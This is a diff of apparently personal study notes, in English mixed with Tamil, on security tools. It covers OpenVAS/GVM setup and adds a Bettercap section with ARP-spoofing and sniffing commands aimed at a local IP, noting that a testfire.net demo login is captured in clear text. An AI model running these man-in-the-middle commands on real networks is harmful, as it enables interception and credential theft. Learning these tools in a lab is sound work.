@@ -96,8 +96,23 @@ sudo gvm-stop
 sudo gvm-start ->ip address starting liye kamiko->copy the ip , paste in firefox http://127.0.0.1:9392
 
 sudo runuser -v-gvm -gvmd --create-user=Smile --password='swedha'  [any usrname & pass]
- Administrator->feedstatus->All the status should  be in current                 
-                           
+ Administrator->feedstatus->All the status should  be in current  
+# BETTERCAP - OPEN SOURCE network , interactive line interface
+                
+sudo bettercap -iface eth0 
+help
+net.probe on
+net.recon on
+net.show
+help arp.spoof
+set arp.spoof.fullduplex true
+set arp.spoof.targets 192.168.29.2
+arp.spoof on
+net.sniff on
+
+**output**:
+testfire.net login panano[username and password linux la visible aago]
+                          
 
 
 
